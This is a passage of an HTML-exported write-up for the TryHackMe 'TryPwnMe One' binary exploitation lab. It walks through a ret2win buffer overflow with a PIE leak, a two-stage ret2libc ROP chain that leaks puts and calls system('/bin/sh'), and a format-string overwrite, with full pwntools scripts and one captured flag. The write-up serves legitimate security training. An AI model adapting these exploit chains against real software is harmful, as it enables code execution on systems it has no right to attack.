id="1d3e7660-b64c-801c-81a8-ea39ae2400b2" class="">p.recv()<br/>p.sendline(payload)<br/>p.interactive()</p><p id="1d3e7660-b64c-809c-a42e-f812ab8b732e" class="">
+</p><p id="1d3e7660-b64c-8065-a85e-ecbae0e8e007" class="">boom our script is ready </p><figure id="1d3e7660-b64c-8075-bc2b-c8149b276fe4" class="image"><a href="TryPwnMe%20One/image%2024.png"><img style="width:709.9591674804688px" src="TryPwnMe%20One/image%2024.png"/></a></figure><p id="1d3e7660-b64c-80ab-8b24-f03d4ffa3a6a" class="">boom we got the flag </p><p id="1d3e7660-b64c-803d-9b45-e9c49b96647e" class="">
+</p><h1 id="1d3e7660-b64c-8053-baaf-f431c2186935" class="">Random memories</h1><p id="1d3e7660-b64c-8051-9cb5-fad44279653f" class="">
+</p><figure id="1d3e7660-b64c-801a-aad1-c3ee00cb8a0a" class="image"><a href="TryPwnMe%20One/image%2025.png"><img style="width:709.947265625px" src="TryPwnMe%20One/image%2025.png"/></a></figure><p id="1d3e7660-b64c-8027-af82-e93b25f45169" class="">
+</p><p id="1d3e7660-b64c-805d-9421-cdc051e54174" class="">
+</p><p id="1d3e7660-b64c-8060-836f-f7a368e97d8d" class="">we can see that there is no canary in the stack which might be potentiall vulnureable to buffer overflow </p><p id="1d3e7660-b64c-803e-afc0-c0a34ecb7fb9" class="">next let’s read the functions there </p><figure id="1d3e7660-b64c-8074-bebc-df959ae482ab" class="image"><a href="TryPwnMe%20One/image%2026.png"><img style="width:351.9783020019531px" src="TryPwnMe%20One/image%2026.png"/></a></figure><p id="1d3e7660-b64c-8077-98a0-f82a2ebfe6ed" class="">we can see there is again win function which means this program might be return to win </p><figure id="1d3e7660-b64c-8008-a3af-ec20092c52a1" class="image"><a href="TryPwnMe%20One/image%2027.png"><img style="width:709.9710693359375px" src="TryPwnMe%20One/image%2027.png"/></a></figure><p id="1d3e7660-b64c-80b1-94d2-c54399a6ab05" class="">Again this program is vulnureable to bufferoverflow since size of stack is 0x100 and it is taking 0x200 characters as input which means we can perform bufferoverflow </p><p id="1d3e7660-b64c-8083-9cfa-e433378c5f54" class="">first let’s see it’s surce_code from ghidra too </p><figure id="1d3e7660-b64c-80bc-89f9-fed0f01fbcf8" class="image"><a href="TryPwnMe%20One/image%2028.png"><img style="width:416.9728088378906px" src="TryPwnMe%20One/image%2028.png"/></a></figure><p id="1d3e7660-b64c-800c-be0f-dfc1a8fcdaca" class="">when we see the vuln functions with ghidra we can see that it’s leaking the vuln function so let’s first find the offset  calculate the base address then we will calculate the win function address and return to it.</p><p id="1d3e7660-b64c-8038-8aaa-df38d0aba225" class=""> </p><figure id="1d3e7660-b64c-8000-a0e1-d6f4636570e7" class="image"><a href="TryPwnMe%20One/image%2029.png"><img style="width:245.9996795654297px" src="TryPwnMe%20One/image%2029.png"/></a></figure><p id="1d3e7660-b64c-80d8-9bfe-d09d32a2613d" class="">we want to return win to get shelll </p><figure id="1d3e7660-b64c-80c3-8875-f0ceb57efe08" class="image"><a href="TryPwnMe%20One/image%2030.png"><img style="width:709.9829711914062px" src="TryPwnMe%20One/image%2030.png"/></a></figure><p id="1d3e7660-b64c-8088-b8d9-fc2502ea501a" class="">we can see the offset is 264 </p><figure id="1d3e7660-b64c-8048-820c-d08cc650d896" class="image"><a href="TryPwnMe%20One/image%2031.png"><img style="width:709.947265625px" src="TryPwnMe%20One/image%2031.png"/></a></figure><p id="1d3e7660-b64c-8050-bda1-d5263fec0e46" class="">and also the offset of vuln and win function are </p><p id="1d3e7660-b64c-805e-a8de-d75e125cceef" class="">win: 1210 </p><p id="1d3e7660-b64c-80da-94a0-dcf2c2cff703" class="">vuln: 1319 and let’s take one ret address </p><p id="1d3e7660-b64c-80f4-abec-d3a39a20e024" class="">ret : 1434</p><p id="1d3e7660-b64c-804f-9eb0-f82e3d9ac570" class="">now let’s write our exploit </p><p id="1d3e7660-b64c-80c8-8367-de4a1faf249e" class="">from pwn import *</p><p id="1d3e7660-b64c-8073-8852-e3cbdc86cbc0" class="">context.binary = binary = ELF(&quot;./random&quot;)</p><p id="1d3e7660-b64c-80e3-933f-edae28f38299" class="">
+</p><p id="1d3e7660-b64c-80fa-a271-fa59a6248135" class="">p = process()<br/>p.recvuntil(&#x27;secret&#x27;)<br/>vuln_address = int(p.recvline().strip(), 16)<br/>win_offset = 0x1210<br/>vuln_offset = 0x1319<br/>ret_offset = 0x1434<br/>base_address = vuln_address - vuln_offset<br/>win_address = base_address + win_offset<br/>ret_address = base_address + ret_offset<br/>payload = b&quot;A&quot;*264 + p64(ret_address) + p64(win_address)<br/>p.recv()<br/>p.sendline(payload)<br/>p.interactive()</p><p id="1d3e7660-b64c-8027-bce2-ce8773839004" class="">
+</p><figure id="1d3e7660-b64c-8093-9986-d5478c77df7d" class="image"><a href="TryPwnMe%20One/image%2032.png"><img style="width:709.9948120117188px" src="TryPwnMe%20One/image%2032.png"/></a></figure><p id="1d3e7660-b64c-80d1-a2a6-d7d9e100a087" class="">
+</p><p id="1d3e7660-b64c-8031-8343-e5416345773b" class="">THM{Th1s_R4ndom_acc3ss_m3mories_tututut_byp4ssed}</p><p id="1d3e7660-b64c-80a2-8680-ee1a59763804" class="">
+</p><h1 id="1d3e7660-b64c-806d-b058-f4444c4ea9e7" class="">The librarian</h1><figure id="1d3e7660-b64c-80e6-aad8-d40091747c1a" class="image"><a href="TryPwnMe%20One/image%2033.png"><img style="width:709.9948120117188px" src="TryPwnMe%20One/image%2033.png"/></a></figure><p id="1d3e7660-b64c-8084-83a7-e4ec1fdb81a4" class="">In this binary there is no canary which means we can overflow the stack and also no pie which means the base address is not affected by aslr so to exploit this binary what we have to do is first overwrite the buffer then we will return to plt to leak plt and leak libc and then jump libc</p><p id="1d3e7660-b64c-8062-8654-fa520bd08a90" class="">
+</p><p id="1d3e7660-b64c-80f5-b042-d755f0ea3a4c" class="">
+</p><figure id="1d3e7660-b64c-80c2-b270-e266119b90b5" class="image"><a href="TryPwnMe%20One/image%2034.png"><img style="width:709.9829711914062px" src="TryPwnMe%20One/image%2034.png"/></a></figure><p id="1d3e7660-b64c-80dc-9580-d291a29f66ed" class="">
+</p><p id="1d3e7660-b64c-805d-ba37-c590ffc4b93b" class="">The program is vulnureable in the vuln functions since we have set the variable size more than buffer </p><p id="1d3e7660-b64c-8033-add7-db0cd2b1c012" class=""> </p><figure id="1d3e7660-b64c-80a1-b096-c14a7eab58bb" class="image"><a href="TryPwnMe%20One/image%2035.png"><img style="width:709.9829711914062px" src="TryPwnMe%20One/image%2035.png"/></a></figure><p id="1d3e7660-b64c-80db-838d-c82712cd5bd9" class="">
+</p><p id="1d3e7660-b64c-80ad-b652-c375ca64e51d" class="">we can see the offset is 264 </p><p id="1d3e7660-b64c-808b-9359-ccabd9e791a2" class="">offset = 264</p><p id="1d3e7660-b64c-8066-a3a4-d2c7e6056512" class="">and also there is no win or shell function or any other thing by which we can get our shell so to spawn our shell we will return to libc we might use rop gadgets which is mostly used for binary explotiation but first we need pop rdi and ret for now </p><figure id="1d3e7660-b64c-801b-9dbf-c9b5a734e6a4" class="image"><a href="TryPwnMe%20One/image%2036.png"><img style="width:460.8333740234375px" src="TryPwnMe%20One/image%2036.png"/></a></figure><p id="1d3e7660-b64c-80f6-a3c9-e05bf7460e96" class="">here we found both pop rdi and return </p><p id="1d3e7660-b64c-8071-9d69-d1cb2ed68c4c" class="">
+</p><p id="1d3e7660-b64c-80c2-97e7-f31f3d60582d" class="">pop_rdi = 0x400639</p><p id="1d3e7660-b64c-80fb-88a4-fcdf50f40397" class="">ret = 0x40063a</p><p id="1d3e7660-b64c-8033-a740-ce6c5cb03d90" class="">now it’ s time to leak the plt </p><figure id="1d3e7660-b64c-806e-b9bf-e2979f504edf" class="image"><a href="TryPwnMe%20One/image%2037.png"><img style="width:554.9969482421875px" src="TryPwnMe%20One/image%2037.png"/></a></figure><p id="1d3e7660-b64c-80ae-87e3-fb2b83214abb" class="">we also need main address to return again and perform our payload again inorder to return libc </p><p id="1d3e7660-b64c-808a-8f11-f01afbbc3872" class="">main_offset = 0x40067d </p><p id="1d4e7660-b64c-805d-a3a4-ed23b9644572" class="">boom our script is ready now </p><p id="1d4e7660-b64c-802e-8a3e-e28a99672580" class="">
+</p><p id="1d4e7660-b64c-801d-b12f-d975f40679fb" class="">from pwn import *<br/>context.binary = binary = ELF(&quot;./thelibrarian&quot;)<br/>libc = ELF(&quot;./libc.so.6&quot;)<br/>context.terminal = [&#x27;tmux&#x27;, &#x27;splitw&#x27;, &#x27;-h&#x27;]<br/>offset = 264<br/>pop_rdi = 0x400639<br/>ret = 0x40063a<br/>puts_plt = binary.plt[&#x27;puts&#x27;]<br/>puts_got = binary.got[&#x27;puts&#x27;]<br/>main = 0x40067d</p><p id="1d4e7660-b64c-8021-b2ac-dbdcb1087623" class="">#Stage 1: Leak puts address</p><p id="1d4e7660-b64c-807d-ba61-ef12dcc30569" class="">payload = b&quot;A&quot; * offset<br/>payload += p64(pop_rdi)<br/>payload += p64(puts_got)<br/>payload += p64(puts_plt)<br/>payload += p64(main)<br/>p = process()<br/>p.recvuntil(b&quot;:&quot;)<br/>p.sendline(payload)<br/>p.recvuntil(b&#x27;go!\n\n&#x27;)<br/>leak = p.recvline().strip()<br/>leak_puts = u64(leak.ljust(8, b&#x27;\x00&#x27;))<br/>log.success(f&quot;Leaked puts@GLIBC: {hex(leak_puts)}&quot;)</p><p id="1d4e7660-b64c-80b7-9ca6-ea67fd274325" class="">#Calculate libc base</p><p id="1d4e7660-b64c-8087-8a0b-ceddd3ba6d03" class="">libc_base = leak_puts - libc.symbols[&#x27;puts&#x27;]<br/><a href="http://log.info/">log.info</a>(f&quot;Libc base: {hex(libc_base)}&quot;)</p><p id="1d4e7660-b64c-809d-b2bf-d49b07164c74" class="">#Stage 2: Call system(&quot;/bin/sh&quot;)</p><p id="1d4e7660-b64c-8003-97c3-d06c232c0f21" class="">bin_sh = libc_base + next(libc.search(b&quot;/bin/sh&quot;))<br/>system = libc_base + libc.symbols[&#x27;system&#x27;]<br/>payload2 = b&quot;A&quot; * offset<br/>payload2 += p64(ret)  # align the stack<br/>payload2 += p64(pop_rdi)<br/>payload2 += p64(bin_sh)<br/>payload2 += p64(system)<br/>p.recvuntil(b&quot;:&quot;)<br/>p.sendline(payload2)<br/>p.interactive()</p><p id="1d4e7660-b64c-800a-8f8b-ec01406079ac" class="">
+</p><figure id="1d4e7660-b64c-80a1-85d8-fd597e3b768c" class="image"><a href="TryPwnMe%20One/image%2038.png"><img style="width:709.9710693359375px" src="TryPwnMe%20One/image%2038.png"/></a></figure><p id="1d4e7660-b64c-8085-a26d-f7560fb2188b" class="">
+</p><p id="1d4e7660-b64c-8017-9b64-ec25ccc73004" class="">boom our script is ready now </p><figure id="1d4e7660-b64c-80b2-8fb0-e8a07d209f10" class="image"><a href="TryPwnMe%20One/image%2039.png"><img style="width:709.9829711914062px" src="TryPwnMe%20One/image%2039.png"/></a></figure><p id="1d4e7660-b64c-807d-af1d-c79437b8bcaa" class="">
+</p><h1 id="1d4e7660-b64c-8054-8902-fadeffe9b7f5" class="">Not specified </h1><figure id="1d4e7660-b64c-8014-b637-f8e590840784" class="image"><a href="TryPwnMe%20One/image%2040.png"><img style="width:709.9948120117188px" src="TryPwnMe%20One/image%2040.png"/></a></figure><p id="1d4e7660-b64c-80f1-85fc-ce9093c4118b" class="">
+</p><p id="1d4e7660-b64c-804a-ad23-e4ed205efc5e" class="">We can see there is no canary in the stack and also the pie so which makes us easy to exploit this binary if we want to return somewhere or conduct our bufferoverflow</p><p id="1d4e7660-b64c-80df-98a3-f3547e121f2b" class="">
+</p><figure id="1d4e7660-b64c-8041-8272-ea1994ebed8e" class="image"><a href="TryPwnMe%20One/image%2041.png"><img style="width:391.9996032714844px" src="TryPwnMe%20One/image%2041.png"/></a></figure><p id="1d4e7660-b64c-8053-94e0-dae7cff6814f" class="">this challenge is about the return to win since we have seen the win functions </p><figure id="1d4e7660-b64c-803a-8dee-d5d6c94fa63a" class="image"><a href="TryPwnMe%20One/image%2042.png"><img style="width:709.9829711914062px" src="TryPwnMe%20One/image%2042.png"/></a></figure><p id="1d4e7660-b64c-8040-88da-ffd8a86a7629" class="">
+</p><p id="1d4e7660-b64c-80fb-a0f5-eeddfd2c98e1" class="">here we can see there is the format string vulnureability in the printf since no format is specified let’s explore it</p><figure id="1d4e7660-b64c-80ec-a8ce-e9ee7f1b0eba" class="image"><a href="TryPwnMe%20One/image%2043.png"><img style="width:709.9948120117188px" src="TryPwnMe%20One/image%2043.png"/></a></figure><p id="1d4e7660-b64c-806e-99d4-ec317a4963c2" class="">we can see that format string begins with sixth position </p><p id="1d4e7660-b64c-80a0-a086-e7bcbe827501" class="">now let’s write our script and exploit using pwn tools</p><figure id="1d4e7660-b64c-8099-9ce1-f0f81522672e" class="image"><a href="TryPwnMe%20One/image%2044.png"><img style="width:643.989990234375px" src="TryPwnMe%20One/image%2044.png"/></a></figure><p id="1d4e7660-b64c-8062-b47d-ded4345239e6" class="">here our script is ready we have overwrite exit with win functions easy peasy </p><figure id="1d4e7660-b64c-8024-aab5-c6b64a5f0e29" class="image"><a href="TryPwnMe%20One/image%2045.png"><img style="width:709.9829711914062px" src="TryPwnMe%20One/image%2045.png"/></a></figure></div></article><span class="sans" style="font-size:14px;padding-top:2em"></span></body></html>
